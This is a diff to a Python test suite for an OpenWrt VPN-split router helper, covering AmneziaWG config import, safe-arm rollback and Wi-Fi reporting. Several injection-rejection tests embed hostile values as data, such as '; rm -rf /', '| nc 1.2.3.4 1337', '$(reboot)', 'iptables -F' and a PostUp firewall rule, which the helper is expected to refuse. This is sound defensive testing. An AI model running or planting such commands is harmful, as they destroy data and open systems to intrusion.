@@ -10,6 +10,7 @@ from pathlib import Path
 import subprocess
 import shutil
 import tempfile
+import time
 import unittest
 import zoneinfo
 
@@ -83,7 +84,13 @@ if name == 'uci':
         elif cur is not None: db[key]=[cur,val]
         else: db[key]=[val]
         dbfile.write_text(json.dumps(db))
-    elif args[0]=='delete': db.pop(args[1],None); dbfile.write_text(json.dumps(db))
+    elif args[0]=='delete':
+        key=store_key(args[1])
+        if '.' in key and key in db and '.' not in key.split('.',1)[1]:
+            for k in [k for k in list(db) if k==key or k.startswith(key+'.')]: db.pop(k,None)
+        else:
+            db.pop(key,None)
+        dbfile.write_text(json.dumps(db))
     elif args[0]=='export': print(json.dumps(db))
     elif args[0]=='show':
         prefix=(args[1]+'.') if len(args)>1 else ''
@@ -205,6 +212,10 @@ elif name=='sysupgrade':
         (root/'backup_mode.txt').write_text(oct(mode))
         tar_path.write_bytes(b'dummy-backup-archive-content')
         sys.exit(0)
+elif name=='iwinfo':
+    if 'phyname' in args:
+        print('phy0')
+        sys.exit(0)
 elif name=='iw':
     if 'station' in args and 'dump' in args:
         sta_file = root / 'iw_station_dump.txt'
@@ -212,6 +223,16 @@ elif name=='iw':
             sys.stdout.write(sta_file.read_text())
         else:
             print("Station aa:bb:cc:dd:ee:ff (on phy0-ap0)\n\trx bytes: 1000\n\ttx bytes: 2000")
+    elif 'survey' in args and 'dump' in args:
+        print("frequency: 5180 MHz [in use]\nnoise: -95 dBm\nchannel active time: 1000 ms\nchannel busy time: 100 ms\nchannel receive time: 50 ms\nchannel transmit time: 50 ms")
+    elif 'info' in args:
+        print("\tchannel 36 (5180 MHz), width: 20 MHz, center1: 5180 MHz")
+    elif 'phy' in args and 'channels' in args:
+        print("* 5180 MHz [36] (20.0 dBm)\n  Maximum TX power: 20.0 dBm\n  Channel widths: 20MHz 40MHz 80MHz 160MHz")
+    elif 'reg' in args and 'get' in args:
+        print("global\ncountry RU: DFS-UNSET")
+    elif 'scan' in args and 'dump' in args:
+        print("BSS 00:11:22:33:44:55(on phy0-ap0)\n\tfreq: 5180\n\tsignal: -60 dBm\n\tlast seen: 120 ms ago\n\tSSID: NeighborWiFi\n\t* primary channel: 36")
     sys.exit(0)
 '''
 
@@ -224,10 +245,17 @@ class HelperTests(unittest.TestCase):
         self.router = self.root/'vpnsplit'
         (self.router/'secrets').mkdir(parents=True)
         self.bin = self.root/'bin'; self.bin.mkdir()
-        for name in ('uci','nft','ip','ifup','ifdown','sleep','awg','logger','date','sysupgrade','ifstatus','ping','pidof','ps','iw','fw4'):
+        for name in ('uci','nft','ip','ifup','ifdown','sleep','awg','logger','date','sysupgrade','ifstatus','ping','pidof','ps','iw','fw4','iwinfo'):
             path=self.bin/name; path.write_text(MOCK); path.chmod(0o755)
         (self.root/'TZ').write_text('UTC0\n')
         (self.root/'uci.json').write_text('{}')
+        (self.root/'proc').mkdir(parents=True, exist_ok=True)
+        (self.root/'proc'/'uptime').write_text('1000.00 2000.00\n')
+        (self.root/'dnsmasq.d').mkdir(parents=True, exist_ok=True)
+        (self.root/'config').mkdir(parents=True, exist_ok=True)
+        (self.root/'sys-net').mkdir(parents=True, exist_ok=True)
+        (self.root/'sys-net'/'phy0-ap0').mkdir(parents=True, exist_ok=True)
+        (self.root/'backups').mkdir(parents=True, exist_ok=True)
         self.routes=self.router/'tunnel-routes.sh'
         self.routes.write_text("#!/bin/sh\nPRIMARY_EP=192.0.2.10\nBACKUP_EP=192.0.2.11\n")
         self.routes.chmod(0o755)
@@ -246,7 +274,9 @@ class HelperTests(unittest.TestCase):
                       '/usr/share/nftables.d':str(self.root/'nftshare'),'/etc/crontabs/root':str(self.root/'cron'),
                       '/etc/init.d':str(services),'/etc/TZ':str(self.root/'TZ'),'/tmp/TZ':str(self.root/'TZ'),
                       '/tmp/pilot':str(self.root/'pilot'),'/tmp/vpnsplit.active':str(self.root/'active'),
-                      '/sys/class/net':str(self.root/'sys-net'),'/etc/hotplug.d':str(self.root/'hotplug')}
+                      '/sys/class/net':str(self.root/'sys-net'),'/etc/hotplug.d':str(self.root/'hotplug'),
+                      '/etc/dnsmasq.d':str(self.root/'dnsmasq.d'),'/etc/config':str(self.root/'config'),
+                      '/proc/uptime':str(self.root/'proc'/'uptime')}
         for before,after in replacements.items(): helper=helper.replace(before,after)
         self.helper=self.root/'helper.sh'; self.helper.write_text(helper)
         self.env=dict(os.environ,PATH=str(self.bin)+os.pathsep+os.environ['PATH'],FIXTURE_ROOT=str(self.root))
@@ -657,6 +687,125 @@ class HelperTests(unittest.TestCase):
         p4.write_text('PrivateKey = aGVsbG9wcml2YXRla2V5MTIzNDU2Nzg5MDEyMzQ1Njc4OTAxMjM=\nPublicKey = aGVsbG9wdWJsaWNrZXkxMjM0NTY3ODkwMTIzNDU2Nzg5MDEyMzQ=\nAddress = 10.0.0.2/32\nJc = $(reboot)\nEndpoint = vpn.example:443\n')
         self.run_helper('apply-key', 'awg0', str(p4), ok=False)
         self.assertEqual(json.loads((self.root / 'uci.json').read_text()), {})
+
+        p5 = self.config(extra='PostUp = iptables -I INPUT -p tcp --dport 22 -j ACCEPT\n')
+        res5 = self.run_helper('apply-key', 'awg0', str(p5), ok=False)
+        self.assertIn("forbidden command directive: PostUp", res5.stderr)
+        self.assertEqual(json.loads((self.root / 'uci.json').read_text()), {})
+
+        p6 = self.config(extra='pre_down = /bin/sh -c reboot\n')
+        res6 = self.run_helper('apply-key', 'awg0', str(p6), ok=False)
+        self.assertIn("forbidden command directive: pre_down", res6.stderr)
+        self.assertEqual(json.loads((self.root / 'uci.json').read_text()), {})
+
+        p7 = self.config(extra='# $(reboot)\n')
+        self.run_helper('apply-key', 'awg0', str(p7), ok=False)
+        self.assertEqual(json.loads((self.root / 'uci.json').read_text()), {})
+
+        # Single I1 test verifying rejection is strictly from ';' / invalid format
+        p_i1 = self.router / 'secrets' / 'single_i1_cmd.conf'
+        p_i1.write_text(
+            "PrivateKey = aGVsbG9wcml2YXRla2V5MTIzNDU2Nzg5MDEyMzQ1Njc4OTAxMjM=\n"
+            "PublicKey = aGVsbG9wdWJsaWNrZXkxMjM0NTY3ODkwMTIzNDU2Nzg5MDEyMzQ=\n"
+            "Address = 10.0.0.2/32\n"
+            "Jc = 4\n"
+            "Endpoint = vpn.example:443\n"
+            "I1 = <r 2>; iptables -F\n"
+        )
+        res_i1 = self.run_helper('apply-key', 'awg0', str(p_i1), ok=False)
+        self.assertIn("invalid format for I1", res_i1.stderr)
+        self.assertEqual(json.loads((self.root / 'uci.json').read_text()), {})
+
+        # Single I2–I5 tests verifying each init packet format is validated and commands are rejected
+        for idx, evil_val in enumerate([
+            "<rd 4> && reboot",
+            "<rc 8> | nc 1.2.3.4 1337",
+            "<t>; rm -rf /",
+            "<b 0x1234> ; uci set firewall.test=1",
+        ], start=2):
+            p_i = self.router / 'secrets' / f'single_i{idx}_cmd.conf'
+            p_i.write_text(
+                "PrivateKey = aGVsbG9wcml2YXRla2V5MTIzNDU2Nzg5MDEyMzQ1Njc4OTAxMjM=\n"
+                "PublicKey = aGVsbG9wdWJsaWNrZXkxMjM0NTY3ODkwMTIzNDU2Nzg5MDEyMzQ=\n"
+                "Address = 10.0.0.2/32\n"
+                "Jc = 4\n"
+                "Endpoint = vpn.example:443\n"
+                f"I{idx} = {evil_val}\n"
+            )
+            res_i = self.run_helper('apply-key', 'awg0', str(p_i), ok=False)
+            self.assertIn(f"invalid format for I{idx}", res_i.stderr)
+            self.assertEqual(json.loads((self.root / 'uci.json').read_text()), {})
+
+        p9 = self.config(extra='I1 = <r 2>$(reboot)\n')
+        self.run_helper('apply-key', 'awg0', str(p9), ok=False)
+        self.assertEqual(json.loads((self.root / 'uci.json').read_text()), {})
+
+        # Keys with benign prefixes (e.g. ScriptTimeout, CommandOption, PostUpdate) must NOT be rejected
+        p_benign = self.router / 'secrets' / 'benign_directive_prefixes.conf'
+        p_benign.write_text(
+            "PrivateKey = aGVsbG9wcml2YXRla2V5MTIzNDU2Nzg5MDEyMzQ1Njc4OTAxMjM=\n"
+            "PublicKey = aGVsbG9wdWJsaWNrZXkxMjM0NTY3ODkwMTIzNDU2Nzg5MDEyMzQ=\n"
+            "Address = 10.0.0.2/32\n"
+            "Jc = 4\n"
+            "Endpoint = vpn.example:443\n"
+            "ScriptTimeout = 30\n"
+            "CommandOption = fast\n"
+            "PostUpdate = off\n"
+        )
+        res_benign = self.run_helper('apply-key', 'awg0', str(p_benign))
+        self.assertIn('address=10.0.0.2/32', res_benign.stdout)
+
+    def test_amnezia_wg_2_random_bytes_init_packet_accepted(self):
+        awg2_conf = (
+            "[Interface]\n"
+            "PrivateKey = aGVsbG9wcml2YXRla2V5MTIzNDU2Nzg5MDEyMzQ1Njc4OTAxMjM=\n"
+            "Address = 100.101.219.172/32\n"
+            "Jc = 5\n"
+            "Jmin = 10\n"
+            "Jmax = 80\n"
+            "S1 = 1131\n"
+            "S2 = 1018\n"
+            "S3 = 943\n"
+            "S4 = 12\n"
+            "H1 = 1\n"
+            "H2 = 2\n"
+            "H3 = 3\n"
+            "H4 = 4\n"
+            "HeaderProtectionKey = aGVsbG9oZWFkZXJwcm90ZWN0aW9ua2V5MTIzNDU2Nzg=\n"
+            "RekeyAfterTime = 100-120\n"
+            "RekeyTimeout = 3-8\n"
+            "RejectAfterTime = 150-180\n"
+            "KeepaliveTimeout = 7-13\n"
+            "MaxHandshakeAttempts = 15-20\n"
+            "ContentPaddingAddition = 10-100\n"
+            "I1 = <r 2><b 0x818000010001000000000354526b044d61696c0272550000010001c00c000100010000001e00045fa32938>\n"
+            "I2 = <rd 4>\n"
+            "I3 = <rc 8>\n"
+            "I4 = <t>\n"
+            "I5 = <b 0xabcd>\n"
+            "\n"
+            "[Peer]\n"
+            "PublicKey = aGVsbG9wdWJsaWNrZXkxMjM0NTY3ODkwMTIzNDU2Nzg5MDEyMzQ=\n"
+            "PresharedKey = aGVsbG9wcmVzaGFyZWRrZXkxMjM0NTY3ODkwMTIzNDU2Nzg=\n"
+            "Endpoint = 153.76.213.249:1961\n"
+            "AllowedIPs = 0.0.0.0/0, ::/0\n"
+            "PersistentKeepalive = 25-35\n"
+        )
+        p = self.router / 'secrets' / 'awg2.conf'
+        p.write_text(awg2_conf)
+        res = self.run_helper('apply-key', 'awg0', str(p))
+        self.assertIn('address=100.101.219.172/32', res.stdout)
+        data = json.loads((self.root / 'uci.json').read_text())
+        self.assertEqual(data.get('network.awg0.awg_jc'), '5')
+        self.assertEqual(data.get('network.awg0.awg_s3'), '943')
+        self.assertEqual(data.get('network.awg0.awg_s4'), '12')
+        self.assertEqual(data.get('network.awg0.awg_i1'), '<r 2><b 0x818000010001000000000354526b044d61696c0272550000010001c00c000100010000001e00045fa32938>')
+        self.assertEqual(data.get('network.awg0.awg_i2'), '<rd 4>')
+        self.assertEqual(data.get('network.awg0.awg_i3'), '<rc 8>')
+        self.assertEqual(data.get('network.awg0.awg_i4'), '<t>')
+        self.assertEqual(data.get('network.awg0.awg_i5'), '<b 0xabcd>')
+        self.assertEqual(data.get('network.awg0.awg_rekey_after_time'), '100-120')
+        self.assertEqual(data.get('network.awg0_peer.persistent_keepalive'), '25-35')
 
     def test_real_amnezia_wg_config_accepted(self):
         real_conf = (
@@ -2462,9 +2611,333 @@ class HelperTests(unittest.TestCase):
         self.assertNotIn('eth0;touch', out)
         self.assertNotIn('pwned', out)
 
+    def test_ensure_probe_cron_does_not_touch_flash_when_already_installed(self):
+        cron = self.root / 'cron'
+        cron.write_text('* * * * * PILOT_CLIENT=cron sh /etc/vpnsplit/pilot.sh probe # pilot-probe\n')
+        old_mtime = 1_700_000_000
+        os.utime(cron, (old_mtime, old_mtime))
+        self.env['PIDOF_ALIVE'] = 'crond'
+        self.run_helper('health')
+        self.assertEqual(int(cron.stat().st_mtime), old_mtime, 'health must not touch crontab when probe lines already exist')
 
+    def test_probe_does_not_failover_to_direct_when_tunnel_targets_are_unknown(self):
+        (self.root / 'sys-net' / 'awg0').mkdir(parents=True)
+        (self.root / 'uci.json').write_text(json.dumps({
+            'network.awg0': 'interface',
+            'network.awg0.proto': 'amneziawg',
+            'firewall.@zone[0].name': 'wan',
+            'firewall.@zone[0].network': 'wan',
+        }))
+        (self.root / 'active').write_text('awg0\n')
+        (self.root / 'vpnsplit').mkdir(exist_ok=True)
+        (self.root / 'vpnsplit' / 'dns.conf').write_text('')
+        self.env['TEST_IFSTATUS'] = json.dumps({
+            'up': True, 'l3_device': 'eth0',
+            'route': [{'target': '0.0.0.0', 'mask': 0, 'nexthop': '10.0.0.1'}],
+            'ipv4-address': [{'address': '10.0.0.2', 'mask': 24}],
+            'dns-server': ['10.0.0.53'],
+        })
+        self.env['PING_OK'] = '10.0.0.1 10.0.0.53'
+        res = self.run_helper('probe')
+        self.assertIn('probe_awg0=unknown\n', res.stdout)
+        self.assertEqual((self.root / 'active').read_text().strip(), 'awg0', 'unknown tunnel targets must not trigger failover to direct')
 
+    def test_probe_wan_skips_zero_gateway_on_pppoe(self):
+        (self.root / 'uci.json').write_text(json.dumps({
+            'firewall.@zone[0].name': 'wan',
+            'firewall.@zone[0].network': 'wan',
+        }))
+        self.env['TEST_IFSTATUS'] = json.dumps({
+            'up': True, 'l3_device': 'pppoe-wan',
+            'route': [{'target': '0.0.0.0', 'mask': 0, 'nexthop': '0.0.0.0'}],
+            'ipv4-address': [{'address': '198.51.100.2', 'mask': 32}],
+            'dns-server': ['198.51.100.53'],
+        })
+        self.env['PING_OK'] = '198.51.100.53'
+        res = self.run_helper('probe')
+        self.assertIn('wan_state=ok\n', res.stdout)
+        pings = self.logged_commands('ping')
+        self.assertFalse(any('0.0.0.0' in args for args in pings), f'must not ping 0.0.0.0 gateway: {pings}')
 
+    def test_iface_set_preserves_glob_characters_in_pppoe_password(self):
+        (self.root / 'uci.json').write_text(json.dumps({
+            'network.wan': 'interface',
+            'network.wan.proto': 'pppoe',
+        }))
+        self.env['PILOT_SKIP_RELOAD'] = '1'
+        self.run_helper(
+            'iface-set', 'wan',
+            stdin='proto=pppoe\nusername=user1\npassword=p*a?s[1]s\n',
+        )
+        db = json.loads((self.root / 'uci.json').read_text())
+        self.assertEqual(db.get('network.wan.password'), 'p*a?s[1]s')
+
+    def test_update_zapret_rejects_invalid_version(self):
+        res = self.run_helper('update-zapret', '../evil;id', ok=False)
+        self.assertIn('invalid_version=1', res.stderr)
+
+    def test_safe_arm_validation_and_confirm(self):
+        res_sec = self.run_helper('safe-arm', '5', 'network', ok=False)
+        self.assertIn('seconds must be 20..600', res_sec.stderr)
+
+        res_cfg = self.run_helper('safe-arm', '30', 'unsupported_config', ok=False)
+        self.assertIn('cannot be guarded', res_cfg.stderr)
+
+        (self.root / 'config' / 'network').write_text('config interface "lan"\n')
+        res_arm = self.run_helper('safe-arm', '45', 'network', stdin='Test safe change\n')
+        self.assertIn('remaining=45', res_arm.stdout)
+        safe_dir = self.root / 'pilot-safe'
+        self.assertTrue(safe_dir.exists())
+        self.assertTrue((safe_dir / 'network.cfg').exists())
+
+        res_confirm = self.run_helper('safe-confirm')
+        self.assertIn('ok', res_confirm.stdout)
+        self.assertFalse(safe_dir.exists())
+
+        res_confirm2 = self.run_helper('safe-confirm')
+        self.assertIn('nothing pending', res_confirm2.stdout)
+
+    def test_safe_rollback_restores_config(self):
+        cfg_file = self.root / 'config' / 'wireless'
+        cfg_file.write_text('original wireless config\n')
+        self.run_helper('safe-arm', '60', 'wireless', stdin='Updating wifi\n')
+
+        cfg_file.write_text('broken wireless config\n')
+
+        self.run_helper('safe-rollback')
+        self.assertEqual(cfg_file.read_text(), 'original wireless config\n')
+
+    def test_safe_arm_with_legacy_epoch_timer_does_not_rollback(self):
+        cfg_file = self.root / 'config' / 'wireless'
+        cfg_file.write_text('original wireless config\n')
+        safe_dir = self.root / 'pilot-safe'
+        safe_dir.mkdir()
+        (safe_dir / 'wireless.cfg').write_text('original wireless config\n')
+
+        now_res = subprocess.run(['date', '+%s'], capture_output=True, text=True, env=self.env, check=True)
+        epoch_deadline = int(now_res.stdout.strip()) + 60
+        (safe_dir / 'deadline').write_text(f'{epoch_deadline}\n')
+
+        res_legacy = self.run_helper('safe-status')
+        self.assertIn('armed=1\n', res_legacy.stdout)
+        self.assertIn('remaining=60\n', res_legacy.stdout)
+
+        cfg_file.write_text('updated wireless config\n')
+        legacy_timer_script = f'''
+echo $$ > "{safe_dir / 'timer'}"
+while [ "$(cat "{safe_dir / 'timer'}" 2>/dev/null)" = "$$" ]; do
+    d=$(cat "{safe_dir / 'deadline'}" 2>/dev/null)
+    if [ -n "$d" ] && [ "$(date +%s)" -ge "$d" ]; then
+        /bin/sh "{self.helper}" safe-rollback timer >/dev/null 2>&1
+        exit 0
+    fi
+    sleep 0.1
+done
+'''
+        timer_proc = subprocess.Popen(['/bin/sh', '-c', legacy_timer_script], env=self.env)
+        try:
+            deadline_wait = time.monotonic() + 3.0
+            while not (safe_dir / 'timer').exists() and time.monotonic() < deadline_wait:
+                time.sleep(0.05)
+            self.assertEqual((safe_dir / 'timer').read_text().strip(), str(timer_proc.pid))
+
+            (self.root / 'commands.jsonl').unlink(missing_ok=True)
+            res_arm = self.run_helper('safe-arm', '90', 'wireless', stdin='Migrated safe change\n')
+            self.assertIn('remaining=90\n', res_arm.stdout)
+
+            # The legacy epoch timer must exit cleanly without rolling back the new arm.
+            self.assertEqual(timer_proc.wait(timeout=3), 0)
+            self.assertFalse((safe_dir / 'deadline').exists())
+            self.assertEqual((safe_dir / 'deadline_mono').read_text().strip(), '1090')
+            self.assertEqual(cfg_file.read_text(), 'updated wireless config\n')
+            self.assertEqual(self.logged_commands('uci'), [])
+
+            res_status = self.run_helper('safe-status')
+            self.assertIn('armed=1\n', res_status.stdout)
+            self.assertIn('remaining=90\n', res_status.stdout)
+        finally:
+            if timer_proc.poll() is None:
+                timer_proc.kill()
+                timer_proc.wait(timeout=2)
+
+    def test_safe_rollback_reverts_uci_even_when_config_file_unchanged(self):
+        (self.root / 'config' / 'wireless').write_text('config wifi-device "radio0"\n')
+        (self.root / 'config' / 'network').write_text('config interface "lan"\n')
+        self.run_helper('safe-arm', '60', 'wireless', 'network', stdin='Staged UCI edit\n')
+
+        # Simulate SSH drop between `uci set` and `uci commit`: disk files match snapshots.
+        (self.root / 'commands.jsonl').unlink(missing_ok=True)
+        res = self.run_helper('safe-rollback')
+        self.assertEqual(res.stdout.strip(), 'rolled_back=')
+
+        uci_calls = self.logged_commands('uci')
+        self.assertIn(['-q', 'revert', 'wireless'], uci_calls)
+        self.assertIn(['-q', 'revert', 'network'], uci_calls)
+
+    def test_safe_rollback_restores_forget_device_side_files(self):
+        dhcp_cfg = self.root / 'config' / 'dhcp'
+        dhcp_cfg.write_text('config host\n\toption mac "aa:bb:cc:dd:ee:ff"\n')
+        (self.root / 'uci.json').write_text(json.dumps({
+            'dhcp.host0': 'host',
+            'dhcp.host0.mac': 'aa:bb:cc:dd:ee:ff',
+            'dhcp.host0.name': 'phone',
+        }))
+        names_file = self.router / 'device-names'
+        names_file.write_text('aa:bb:cc:dd:ee:ff\tMyPhone\n')
+        mdns_file = self.root / 'pilot-mdns'
+        mdns_file.write_text('aa:bb:cc:dd:ee:ff\t192.0.2.50\tmyphone.local\n')
+        leases_file = self.root / 'dhcp.leases'
+        leases_file.write_text('1700000000 aa:bb:cc:dd:ee:ff 192.0.2.50 phone *\n')
+        self.env['PILOT_DHCP_LEASES'] = str(leases_file)
+        bypass = self.bypass_file()
+        bypass.write_text('BYPASS_IPS="192.0.2.50 "\n')
+
+        self.run_helper('safe-arm', '60', 'dhcp', stdin='Forget phone\n')
+        # Simulate deletion of /etc/config/dhcp host entry + side-file cleanup.
+        dhcp_cfg.write_text('# host removed\n')
+        self.run_helper('forget-device', 'aa:bb:cc:dd:ee:ff', '192.0.2.50')
+
+        self.assertNotIn('MyPhone', names_file.read_text())
+        self.assertNotIn('myphone.local', mdns_file.read_text())
+        self.assertEqual(leases_file.read_text(), '')
+        self.assertEqual(bypass.read_text().strip(), 'BYPASS_IPS=""')
+
+        (self.root / 'commands.jsonl').unlink(missing_ok=True)
+        (self.root / 'ip-rules').unlink(missing_ok=True)
+        self.run_helper('safe-rollback')
+
+        self.assertEqual(dhcp_cfg.read_text(), 'config host\n\toption mac "aa:bb:cc:dd:ee:ff"\n')
+        self.assertEqual(names_file.read_text(), 'aa:bb:cc:dd:ee:ff\tMyPhone\n')
+        self.assertEqual(mdns_file.read_text(), 'aa:bb:cc:dd:ee:ff\t192.0.2.50\tmyphone.local\n')
+        self.assertEqual(leases_file.read_text(), '1700000000 aa:bb:cc:dd:ee:ff 192.0.2.50 phone *\n')
+        self.assertEqual(bypass.read_text(), 'BYPASS_IPS="192.0.2.50 "\n')
+        self.assertIn('rule add from 192.0.2.50/32 table 200', (self.root / 'ip-rules').read_text())
+
+    def test_wan_if_name_and_tunnel_dns_do_not_expand_globs_in_uci(self):
+        (self.root / 'uci.json').write_text(json.dumps({
+            'network.wan': 'interface',
+            'network.wan.proto': 'pppoe',
+            'network.wan.password': '*',
+            'network.wan.ipaddr': '192.0.2.50',
+            'network.wan.dns': '198.51.100.2',
+            'network.awg0': 'interface',
+            'network.awg0.proto': 'amneziawg',
+            'network.awg0.dns': '198.51.100.53',
+        }))
+        decoy_dir = self.root / 'glob_cwd'
+        decoy_dir.mkdir()
+        (decoy_dir / 'decoy_a').write_text('x')
+        (decoy_dir / 'network.wan.password=decoy').write_text('x')
+        (decoy_dir / '192.0.2.50').write_text('x')
+
+        helper_text = self.helper.read_text()
+        prelude = helper_text.split('\ncase "$CMD" in\n', 1)[0]
+        probe_script = f'''{prelude}
+cd "{decoy_dir}"
+set -f
+w=$(wan_if_name)
+wan_if_name >/dev/null
+tunnel_dns_candidates awg0 >/dev/null
+case "$-" in *f*) echo "noglob_preserved=1" ;; *) echo "noglob_preserved=0" ;; esac
+echo "wan=$w"
+set +f
+cands=$(tunnel_dns_candidates awg0)
+tunnel_dns_candidates awg0 >/dev/null
+case "$-" in *f*) echo "glob_restored=0" ;; *) echo "glob_restored=1" ;; esac
+echo "cands=$cands"
+'''
+        res = subprocess.run(['/bin/sh', '-c', probe_script, 'helper', 'status'], capture_output=True, text=True, env=self.env, timeout=10, check=True)
+        self.assertIn('wan=wan\n', res.stdout)
+        self.assertIn('noglob_preserved=1\n', res.stdout)
+        self.assertIn('glob_restored=1\n', res.stdout)
+        self.assertIn('cands=198.51.100.53\n', res.stdout)
+
+    def test_safe_arm_and_backups_enforce_0700_and_0600_permissions(self):
+        cfg_file = self.root / 'config' / 'wireless'
+        cfg_file.write_text('config wifi-device "radio0"\n')
+        (self.root / 'uci.json').write_text(json.dumps({
+            'wireless.radio0': 'wifi-device',
+            'wireless.default_radio0': 'wifi-iface',
+        }))
+
+        self.run_helper('safe-arm', '60', 'wireless', stdin='Safe perms test\n')
+        safe_dir = self.root / 'pilot-safe'
+        self.assertEqual(safe_dir.stat().st_mode & 0o777, 0o700)
+        self.assertEqual((safe_dir / 'wireless.cfg').stat().st_mode & 0o777, 0o600)
+        self.assertEqual((safe_dir / 'titles').stat().st_mode & 0o777, 0o600)
+
+        self.run_helper('set-wifi', '0', stdin='ssid=Net\n')
+        backups_dir = self.root / 'backups'
+        self.assertEqual(backups_dir.stat().st_mode & 0o777, 0o700)
+        uci_backups = list(backups_dir.glob('wireless-*.uci'))
+        self.assertTrue(uci_backups)
+        for bak in uci_backups:
+            self.assertEqual(bak.stat().st_mode & 0o777, 0o600)
+
+    def test_safe_rollback_with_stale_timer_token_does_not_revert_new_round(self):
+        cfg_file = self.root / 'config' / 'network'
+        cfg_file.write_text('round1-original\n')
+        self.run_helper('safe-arm', '60', 'network', stdin='Round 1\n')
+        safe_dir = self.root / 'pilot-safe'
+        stale_token = (safe_dir / 'token').read_text().strip()
+        self.assertTrue(stale_token)
+        self.run_helper('safe-confirm')
+
+        cfg_file.write_text('round2-updated\n')
+        self.run_helper('safe-arm', '60', 'network', stdin='Round 2\n')
+        new_token = (safe_dir / 'token').read_text().strip()
+        # Even if round 2 was armed in the same second, keep distinct tokens or verify mismatch guard:
+        if new_token == stale_token:
+            (safe_dir / 'token').write_text(stale_token + '-round2\n')
+
+        res_stale = self.run_helper('safe-rollback', 'timer', stale_token)
+        self.assertIn('nothing pending', res_stale.stdout)
+        self.assertTrue(safe_dir.exists())
+        self.assertEqual(cfg_file.read_text(), 'round2-updated\n')
+
+        res_legacy_timer = self.run_helper('safe-rollback', 'timer')
+        self.assertIn('nothing pending', res_legacy_timer.stdout)
+        self.assertTrue(safe_dir.exists())
+
+    def test_domains_and_set_domains_roundtrip(self):
+        (self.router / 'dns.conf').write_text('RU_DNS="192.168.1.1"\nGLOBAL_DNS="10.2.0.1"\n')
+        res_set = self.run_helper(
+            'set-domains',
+            stdin='direct=yandex.ru\ndirect=vk.com\nvpn=netflix.com\n'
+        )
+        self.assertIn('ok', res_set.stdout)
+
+        res_get = self.run_helper('domains')
+        self.assertIn('direct:yandex.ru', res_get.stdout)
+        self.assertIn('direct:vk.com', res_get.stdout)
+        self.assertIn('vpn:netflix.com', res_get.stdout)
+
+    def test_wifi_air_validation_and_reporting(self):
+        res_bad = self.run_helper('wifi-air', '15', ok=False)
+        self.assertIn('seconds must be 1..10', res_bad.stderr)
+
+        (self.root / 'uci.json').write_text(json.dumps({
+            'wireless.radio0': 'wifi-device',
+            'wireless.radio0.band': '5g',
+        }))
+        res = self.run_helper('wifi-air', '1')
+        self.assertIn('radio=0|', res.stdout)
+        self.assertIn('bss=0|', res.stdout)
+
+    def test_safe_rollback_clears_tuns_cache_and_iface_file(self):
+        cfg_file = self.root / 'config' / 'network'
+        cfg_file.write_text('config interface "wan"\n')
+        tuns_cache = self.root / 'pilot-tuns.cache'
+        tuns_cache.write_text('1700000000|fp1|awg0\n')
+        iface_file = self.root / 'pilot-ifaces'
+        iface_file.write_text('router=192.168.1.1\tport=wan\tproto=dhcp\n')
+
+        self.run_helper('safe-arm', '60', 'network', stdin='Rollback cache cleanup\n')
+        cfg_file.write_text('config interface "wan"\n\toption proto "static"\n')
+        self.run_helper('safe-rollback')
+
+        self.assertFalse(tuns_cache.exists(), '/tmp/pilot-tuns.cache must be removed on safe-rollback')
+        self.assertFalse(iface_file.exists(), '/tmp/pilot-ifaces must be removed on safe-rollback')
 
 if __name__=='__main__':
     parser=argparse.ArgumentParser(); parser.add_argument('--work-dir',required=True); parser.add_argument('--source-root')
